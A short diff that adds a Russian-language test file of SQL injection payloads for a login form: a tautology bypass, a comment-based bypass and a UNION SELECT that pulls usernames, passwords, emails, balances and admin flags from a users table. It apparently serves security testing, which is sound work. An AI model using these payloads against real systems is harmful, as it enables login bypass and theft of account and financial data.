@@ -1,0 +1,13 @@
+# SQL Injection - Примеры для тестирования
+
+# 1. Вход без пароля
+Логин: admin' OR '1'='1'--
+Пароль: (любой)
+
+# 2. Комментарии
+Логин: admin'--
+Пароль: (любой)
+
+# 3. UNION-атака
+Логин: ' UNION SELECT username, password, email, balance, is_admin FROM users--
+Пароль: (любой)
